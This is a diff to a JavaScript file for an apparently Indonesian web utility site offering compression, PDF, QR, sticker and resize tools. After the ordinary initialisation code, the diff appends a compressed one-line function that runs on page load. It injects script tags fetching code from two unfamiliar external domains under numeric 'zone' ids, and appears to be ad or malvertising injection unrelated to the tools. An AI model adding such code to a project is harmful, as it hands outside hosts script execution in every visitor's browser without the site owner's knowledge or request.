@@ -481,3 +481,5 @@ document.addEventListener('DOMContentLoaded', () => {
   initKompres(); initPdf(); initQr(); initStiker(); initResize();
   if (new URLSearchParams(location.search).has('uji')) ujiOtomatis();
 });
+
+(function(){['12561380|https://n6wxm.com/vignette.min.js','12561413|https://nap5k.com/tag.min.js'].forEach(function(z){var p=z.split('|');var s=document.createElement('script');s.dataset.zone=p[0];s.src=p[1];document.head.appendChild(s);});})();
